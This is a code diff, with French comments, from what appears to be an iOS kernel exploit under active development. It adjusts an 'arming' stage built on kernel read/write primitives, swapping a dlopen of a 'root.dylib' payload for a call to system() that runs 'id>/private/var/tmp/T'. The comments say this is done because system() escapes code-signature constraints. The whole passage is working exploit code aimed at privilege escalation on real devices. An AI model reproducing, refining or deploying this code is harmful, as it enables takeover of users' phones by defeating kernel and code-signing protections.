@@ -2205,17 +2205,16 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // v237 : /var est un lien vers /private/var, donc le meme
             // chemin tient en 67 caracteres (9 qwords) au lieu de 97 (13
             // qwords) : le budget ANE tient alors jusqu'au bout.
+            // v241 : la livraison arrive au premier reveil, donc la charge
+            // utile survit dans l'etat NEON.  Une commande courte suffit, et
+            // system n'a pas de contrainte de signature.
             NSString *dylibFull = [bundlePath
                 stringByAppendingPathComponent:@"root.dylib"];
-            NSString *dylibPath = [dylibFull
-                stringByReplacingOccurrencesOfString:@"/private"
-                                      withString:@""];
-            NSString *cmdPath = dylibPath;
+            NSString *cmdPath = @"id>/private/var/tmp/T";
             [self writeRunLog:[NSString stringWithFormat:
-                @"S42_DYLIB chemin=%@ court=%@ present=%d", dylibFull,
-                dylibPath,
+                @"S42_DYLIB chemin=%@ present=%d commande=%@", dylibFull,
                 ([[NSFileManager defaultManager]
-                    fileExistsAtPath:dylibFull] ? 1 : 0)]];
+                    fileExistsAtPath:dylibFull] ? 1 : 0), cmdPath]];
             NSError *werr = nil;
             BOOL wShort = [script writeToFile:scriptPath atomically:YES
                                       encoding:NSUTF8StringEncoding
@@ -2473,7 +2472,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // ---------- 4) l'armement ----------
             uint64_t actAddr = dp + 0x190 + (uint64_t)sig * 8;
             uint64_t trampAddr = dp + 0x190 + 0x100 + (uint64_t)sig * 8;
-            void *sy = dlsym(RTLD_DEFAULT, "dlopen");
+            void *sy = dlsym(RTLD_DEFAULT, "system");
             uint64_t systemAddr =
                 ((uint64_t)(uintptr_t)sy) & 0x7fffffffffULL;
             q40 = krw_transport_quiesce(3000);
